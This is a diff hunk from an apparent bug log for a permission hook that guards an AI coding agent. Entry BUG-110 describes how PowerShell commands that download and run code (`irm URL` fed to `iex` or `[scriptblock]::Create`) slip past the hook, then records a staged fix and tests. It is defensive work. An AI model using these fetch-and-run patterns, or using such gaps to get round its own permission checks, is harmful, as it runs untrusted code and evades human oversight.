@@ -3009,7 +3009,7 @@ Re-probe at `5b3fa8f`, P8. PowerShell tool, bypass mode: `$s = irm https://examp
 
 Cause: `Invoke-Expression` is judged only on its stdin, and `[scriptblock]::Create` with an argument that is not spelled out only marks the command uncertain.
 
-Not started.
+**Fix (staged, not applied).** `commandWrites()` reads PowerShell `$v = <pipeline>` as the pipeline and remembers a variable a fetch filled in `found.fetchedVars`; `runsFetched()` counts `iex $v` with such a variable as a run of fetched code; `[scriptblock]::Create(X)` with a fetched X or such a variable is judged after the stages through `scriptsFromStrings`. Tests "BUG-110: ..." in `tests/hook.test.js`: the report's two inputs, `$s = irm URL; & ([scriptblock]::Create($s))`, and silent `$d = Get-Date; iex $d` and `$r = irm URL; $r | ConvertTo-Json`; 3 of 5 red at `623358b`, 5 of 5 green.
 
 ### BUG-111: An agent can change installed plugins and Claude Code's plugin records with no ask
 
